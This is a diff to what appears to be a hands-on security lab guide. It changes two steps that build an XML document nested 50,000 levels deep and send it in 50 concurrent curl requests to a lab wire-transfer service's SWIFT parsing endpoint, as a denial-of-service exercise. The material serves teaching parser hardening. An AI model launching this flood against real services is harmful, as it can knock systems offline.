@@ -302,11 +302,11 @@ Now send 50 concurrent requests with deeply nested XML (50,000 levels each). Thi
 
 [source,bash,role=execute,subs=attributes+]
 ----
-PAYLOAD=$(python3 -c "print('<a>'*50000 + 'x' + '</a>'*50000)")
+python3 -c "print('<a>'*50000 + 'x' + '</a>'*50000)" > /tmp/dos-payload.xml
 for i in $(seq 1 50); do
   curl -sk -o /dev/null --max-time 30 -X POST \
     "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
-    -H "Content-Type: text/xml" -d "$PAYLOAD" &
+    -H "Content-Type: text/xml" --data-binary @/tmp/dos-payload.xml &
 done
 echo "Attack launched — waiting for all requests to complete..."
 wait
@@ -654,11 +654,11 @@ Now re-run the full burst attack:
 
 [source,bash,role=execute,subs=attributes+]
 ----
-PAYLOAD=$(python3 -c "print('<a>'*50000 + 'x' + '</a>'*50000)")
+python3 -c "print('<a>'*50000 + 'x' + '</a>'*50000)" > /tmp/dos-payload.xml
 for i in $(seq 1 50); do
   curl -sk -o /dev/null --max-time 30 -X POST \
     "https://wire-transfer-svc-{guid}.{openshift_cluster_ingress_domain}/api/swift/parse" \
-    -H "Content-Type: text/xml" -d "$PAYLOAD" &
+    -H "Content-Type: text/xml" --data-binary @/tmp/dos-payload.xml &
 done
 echo "Attack launched — waiting..."
 wait
